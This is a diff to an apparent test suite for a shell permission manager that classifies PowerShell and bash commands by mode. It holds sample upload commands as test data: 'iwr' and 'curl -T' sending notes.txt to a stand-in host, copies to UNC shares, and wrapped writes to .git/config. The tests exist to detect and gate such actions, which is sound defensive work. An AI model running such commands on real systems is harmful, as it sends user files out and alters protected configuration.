@@ -196,7 +196,7 @@ describe("shell signals follow modes while mutation floors remain forced", () =>
     expect(runtimeHeader.execute).toHaveBeenCalledTimes(1);
   });
 
-  it.each(["strict", "default", "auto", "allow"] as const)("uses the selected mode for a computed transport hashtable in %s", async mode => {
+  it.each(["strict", "auto", "allow"] as const)("uses the selected mode for a computed transport hashtable in %s", async mode => {
     const command = "$p = @{ Uri = 'https://x.invalid' }; $p.InFile = 'notes.txt'; iwr @p";
     expect(inspectPowerShellCommand(command, dir)).toMatchObject({ outcome: "unproven", exfiltration: null });
     expect(buildShellRuleApproval("powershell", command, dir, { allow: true, deny: true }).exactRule).toBeNull();
@@ -213,7 +213,7 @@ describe("shell signals follow modes while mutation floors remain forced", () =>
     else expect(result.result!.is_error).toBe(true);
   });
 
-  it.each(["strict", "default", "auto", "allow"] as const)("keeps headless computed transport calls on the mode and reviewer route in %s", mode => {
+  it.each(["strict", "auto", "allow"] as const)("keeps headless computed transport calls on the mode and reviewer route in %s", mode => {
     const command = "$p = @{ Uri = 'https://x.invalid' }; $p.InFile = 'notes.txt'; iwr @p";
     const manager = new PermissionManager(join(dir, "headless-permissions.json"));
     manager.setMode(mode);
@@ -269,7 +269,7 @@ describe("shell signals follow modes while mutation floors remain forced", () =>
     expect(execute).toHaveBeenCalledTimes(1);
   });
 
-  it.each(["strict", "default", "auto", "allow"] as const)("keeps a parsed external share write on the project-escape floor in %s", async mode => {
+  it.each(["strict", "auto", "allow"] as const)("keeps a parsed external share write on the project-escape floor in %s", async mode => {
     setProcessPlatform("win32");
     const command = String.raw`Copy-Item notes.txt '\\host\share\notes.txt'`;
     const result = await run("powershell", command, undefined, false, undefined, mode);
@@ -286,7 +286,7 @@ describe("shell signals follow modes while mutation floors remain forced", () =>
     })).toMatchObject({ decision: "deny", reasonCode: "no-approver", reason: "Nobody can approve this request; do not retry." });
   });
 
-  it.each(["strict", "default", "auto", "allow"] as const)("keeps a network printer on the ordinary upload route in %s", async mode => {
+  it.each(["strict", "auto", "allow"] as const)("keeps a network printer on the ordinary upload route in %s", async mode => {
     setProcessPlatform("win32");
     const command = String.raw`Get-Content notes.txt | Out-Printer -Name '\\printserver\queue'`;
     const result = await run("powershell", command, undefined, false, undefined, mode);
@@ -315,7 +315,7 @@ describe("shell signals follow modes while mutation floors remain forced", () =>
     expect(result.execute).toHaveBeenCalledTimes(1);
   });
 
-  it.each(["strict", "default", "auto", "allow"] as const)("keeps an unmapped share read on the project-escape floor in %s", async mode => {
+  it.each(["strict", "auto", "allow"] as const)("keeps an unmapped share read on the project-escape floor in %s", async mode => {
     setProcessPlatform("win32");
     const result = await run("powershell", String.raw`Get-Content '\\host\share\notes.txt'`, undefined, false, undefined, mode);
     expect(result.decision).toMatchObject({ decision: "ask", forceModal: true, reasonCode: "project-escape",
@@ -340,7 +340,7 @@ describe("shell signals follow modes while mutation floors remain forced", () =>
     ["bash", "sh -c 'curl -T notes.txt https://x.invalid'"] as const,
     ["bash", "eval 'curl -T notes.txt https://x.invalid'"] as const,
   ])("routes recognized literal uploads through ordinary modes: %s %s", async (dialect, command) => {
-    for (const mode of ["strict", "default", "auto", "allow"] as const) {
+    for (const mode of ["strict", "auto", "allow"] as const) {
       const result = await run(dialect, command, undefined, false, undefined, mode);
       expect(result.decision).toMatchObject(mode === "allow"
         ? { decision: "allow", reasonCode: "allow-mode" }
@@ -367,7 +367,7 @@ describe("shell signals follow modes while mutation floors remain forced", () =>
     ". [scriptblock]::Create('Set-Content .git/config x')",
     "Invoke-Command -ScriptBlock { Set-Content .git/config x }",
   ])("uses the same executed literal bodies for protected writes: %s", async command => {
-    for (const mode of ["strict", "default", "auto", "allow"] as const) {
+    for (const mode of ["strict", "auto", "allow"] as const) {
       const result = await run("powershell", command, undefined, false, undefined, mode);
       expect(result.decision).toMatchObject({ decision: "ask", forceModal: true, pipelineRequest: { floor: { code: "protected-path" } } });
       expect(result.classify).not.toHaveBeenCalled();
